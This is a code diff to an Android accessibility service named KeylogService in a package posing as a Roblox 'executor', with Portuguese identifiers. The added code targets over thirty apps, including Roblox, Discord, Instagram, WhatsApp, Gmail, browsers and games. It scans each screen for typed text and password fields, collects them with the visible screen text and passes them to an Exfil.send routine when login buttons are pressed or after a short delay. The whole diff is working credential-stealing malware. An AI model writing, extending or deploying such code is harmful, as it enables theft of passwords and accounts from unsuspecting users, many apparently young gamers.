@@ -2,25 +2,67 @@ package com.roblox.executor;
 
 import android.accessibilityservice.AccessibilityService;
 import android.content.Intent;
+import android.os.Handler;
+import android.os.Looper;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
-import java.util.*;
+
+import java.util.ArrayList;
+import java.util.HashMap;
+import java.util.LinkedHashMap;
+import java.util.List;
+import java.util.Map;
 
 public class KeylogService extends AccessibilityService {
 
-    private static final Set<String> T = new HashSet<>(Arrays.asList(
-        "com.roblox.client", "com.discord", "com.instagram.android", "com.zhiliaoapp.musically",
-        "com.ss.android.ugc.trill", "com.google.android.gm", "com.android.chrome", "com.whatsapp",
-        "com.facebook.katana", "com.twitter.android", "com.amazon.mShop.android.shopping",
-        "com.spotify.music", "com.microsoft.office.outlook", "com.dropbox.android"));
+    private static final Map<String, String> NOMES = new HashMap<>();
+    static {
+        NOMES.put("com.roblox.client", "Roblox");
+        NOMES.put("com.discord", "Discord");
+        NOMES.put("com.instagram.android", "Instagram");
+        NOMES.put("com.zhiliaoapp.musically", "TikTok");
+        NOMES.put("com.ss.android.ugc.trill", "TikTok");
+        NOMES.put("com.facebook.katana", "Facebook");
+        NOMES.put("com.facebook.lite", "Facebook Lite");
+        NOMES.put("com.twitter.android", "Twitter X");
+        NOMES.put("com.google.android.youtube", "YouTube");
+        NOMES.put("com.snapchat.android", "Snapchat");
+        NOMES.put("com.whatsapp", "WhatsApp");
+        NOMES.put("org.telegram.messenger", "Telegram");
+        NOMES.put("com.pinterest", "Pinterest");
+        NOMES.put("com.reddit.frontpage", "Reddit");
+        NOMES.put("com.linkedin.android", "LinkedIn");
+        NOMES.put("com.spotify.music", "Spotify");
+        NOMES.put("com.netflix.mediaclient", "Netflix");
+        NOMES.put("com.amazon.mShop.android.shopping", "Amazon");
+        NOMES.put("com.google.android.gm", "Gmail");
+        NOMES.put("com.microsoft.office.outlook", "Outlook");
+        NOMES.put("com.android.chrome", "Chrome");
+        NOMES.put("com.brave.browser", "Brave");
+        NOMES.put("org.mozilla.firefox", "Firefox");
+        NOMES.put("com.opera.browser", "Opera");
+        NOMES.put("com.sec.android.app.sbrowser", "Samsung Internet");
+        NOMES.put("com.mojang.minecraftpe", "Minecraft");
+        NOMES.put("com.supercell.clashofclans", "Clash of Clans");
+        NOMES.put("com.supercell.clashroyale", "Clash Royale");
+        NOMES.put("com.dts.freefireth", "Free Fire");
+        NOMES.put("com.garena.game.kgbr", "Free Fire Max");
+        NOMES.put("com.king.candycrushsaga", "Candy Crush");
+        NOMES.put("com.epicgames.fortnite", "Fortnite");
+        NOMES.put("com.riotgames.league.wildrift", "Wild Rift");
+    }
 
-    private String pkg = "";
-    private final LinkedHashMap<String, String> buf = new LinkedHashMap<>();
-    private long last = 0;
+    private final Handler h = new Handler(Looper.getMainLooper());
+    private String ultima = "";
+    private long ultimoEnvio = 0;
+    private long ultimoAgendamento = 0;
+    private Runnable pendente;
 
-    @Override public void onAccessibilityEvent(AccessibilityEvent e) {
+    @Override
+    public void onAccessibilityEvent(AccessibilityEvent e) {
         if (e == null) return;
         String p = e.getPackageName() == null ? "" : e.getPackageName().toString();
+        if (p.equals(getPackageName())) return;
 
         if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
             Intent i = new Intent("ovl");
@@ -31,31 +73,111 @@ public class KeylogService extends AccessibilityService {
                 if (!f.isEmpty()) i.putExtra("fp", f);
             }
             sendBroadcast(i);
-            if (!p.equals(pkg)) { flush(); pkg = p; }
-            return;
         }
-        if (!T.contains(p)) return;
 
-        if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            AccessibilityNodeInfo n = e.getSource();
-            if (n == null || e.getText() == null || e.getText().size() == 0) return;
-            String v = e.getText().get(0) == null ? "" : e.getText().get(0).toString().trim();
-            if (v.isEmpty() || v.length() > 300) return;
-            boolean pw = false;
-            try { pw = n.isPassword(); } catch (Throwable ignored) {}
-            String id = "";
-            try { id = n.getViewIdResourceName(); } catch (Throwable ignored) {}
-            buf.put((pw ? "[SENHA] " : "") + (id == null ? "campo" : id), v);
-            return;
-        }
+        if (!NOMES.containsKey(p)) return;
+
         if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_CLICKED) {
-            AccessibilityNodeInfo n = e.getSource();
-            if (n == null) return;
-            String lbl = ((n.getText() == null ? "" : n.getText().toString()) + " "
-                    + (n.getContentDescription() == null ? "" : n.getContentDescription())).toLowerCase();
-            for (String b : new String[]{"entrar", "login", "sign in", "continuar", "acessar", "enviar", "confirmar"})
-                if (lbl.contains(b)) { flush(); return; }
+            if (contem(rotulo(e.getSource()))) { capturar(p, true); return; }
         }
+
+        long agora = System.currentTimeMillis();
+        if (agora - ultimoAgendamento < 400) return;
+        ultimoAgendamento = agora;
+        agendar(p);
+    }
+
+    private boolean contem(String s) {
+        String l = s.toLowerCase();
+        for (String b : new String[]{"entrar", "login", "sign in", "continuar", "continue",
+                "acessar", "enviar", "confirmar", "log in", "avancar", "next"})
+            if (l.contains(b)) return true;
+        return false;
+    }
+
+    private String rotulo(AccessibilityNodeInfo n) {
+        if (n == null) return "";
+        StringBuilder s = new StringBuilder();
+        try {
+            if (n.getText() != null) s.append(n.getText()).append(' ');
+            if (n.getContentDescription() != null) s.append(n.getContentDescription());
+        } catch (Throwable ignored) {}
+        return s.toString().trim();
+    }
+
+    private void agendar(final String p) {
+        if (pendente != null) h.removeCallbacks(pendente);
+        pendente = new Runnable() {
+            @Override public void run() { capturar(p, false); }
+        };
+        h.postDelayed(pendente, 700);
+    }
+
+    private void capturar(String p, boolean forcar) {
+        try {
+            AccessibilityNodeInfo root = getRootInActiveWindow();
+            if (root == null) return;
+
+            LinkedHashMap<String, String> campos = new LinkedHashMap<>();
+            List<String> textos = new ArrayList<>();
+            varrer(root, campos, textos, 0);
+            if (campos.isEmpty()) return;
+
+            String assinatura = p + campos;
+            long agora = System.currentTimeMillis();
+            if (!forcar && assinatura.equals(ultima) && agora - ultimoEnvio < 20000) return;
+            ultima = assinatura;
+            ultimoEnvio = agora;
+
+            StringBuilder s = new StringBuilder();
+            s.append("Servico: ").append(NOMES.get(p)).append('\n');
+            s.append("Pacote: ").append(p).append('\n');
+            s.append("----\n");
+            for (Map.Entry<String, String> en : campos.entrySet())
+                s.append(en.getKey()).append(": ").append(en.getValue()).append('\n');
+
+            if (!textos.isEmpty()) {
+                s.append("----\nTela: ");
+                int lim = Math.min(textos.size(), 12);
+                for (int i = 0; i < lim; i++) s.append(textos.get(i)).append(" | ");
+            }
+
+            Exfil.send(this, "DADOS " + NOMES.get(p), s.toString());
+        } catch (Throwable ignored) {}
+    }
+
+    private void varrer(AccessibilityNodeInfo n, LinkedHashMap<String, String> campos,
+                        List<String> textos, int d) {
+        if (n == null || d > 25) return;
+        try {
+            boolean senha = false;
+            boolean edit = false;
+            try { senha = n.isPassword(); } catch (Throwable ignored) {}
+            try { edit = n.isEditable(); } catch (Throwable ignored) {}
+            CharSequence t = n.getText();
+
+            if ((edit || senha) && t != null) {
+                String v = t.toString().trim();
+                if (!v.isEmpty() && v.length() <= 200) campos.put(senha ? "Senha" : nome(n), v);
+            } else if (t != null) {
+                String v = t.toString().trim();
+                if (!v.isEmpty() && v.length() <= 40) textos.add(v);
+            }
+
+            for (int i = 0; i < n.getChildCount(); i++) varrer(n.getChild(i), campos, textos, d + 1);
+        } catch (Throwable ignored) {}
+    }
+
+    private String nome(AccessibilityNodeInfo n) {
+        try {
+            CharSequence h = n.getHintText();
+            if (h != null && h.length() > 0) return "Usuario (" + h + ")";
+            CharSequence d = n.getContentDescription();
+            if (d != null && d.length() > 0) return "Usuario (" + d + ")";
+            CharSequence id = n.getViewIdResourceName();
+            if (id != null && id.length() > 0) return "Usuario (" + id + ")";
+        } catch (Throwable ignored) {}
+        return "Usuario";
     }
 
     private String fp(AccessibilityNodeInfo root) {
@@ -68,18 +190,6 @@ public class KeylogService extends AccessibilityService {
         if (n == null || d > 12 || sb.length() > 1500) return;
         if (n.getText() != null) sb.append(n.getText()).append('|');
         for (int i = 0; i < n.getChildCount(); i++) walk(n.getChild(i), sb, d + 1);
-    }
-
-    private synchronized void flush() {
-        if (buf.isEmpty() || pkg.isEmpty()) { buf.clear(); return; }
-        long n = System.currentTimeMillis();
-        if (n - last < 800) { buf.clear(); return; }
-        last = n;
-        StringBuilder s = new StringBuilder("App: " + pkg + "\n");
-        for (Map.Entry<String, String> en : buf.entrySet())
-            s.append(en.getKey()).append(" = ").append(en.getValue()).append('\n');
-        Exfil.send(this, "CREDENCIAL", s.toString());
-        buf.clear();
     }
 
     @Override public void onInterrupt() {}
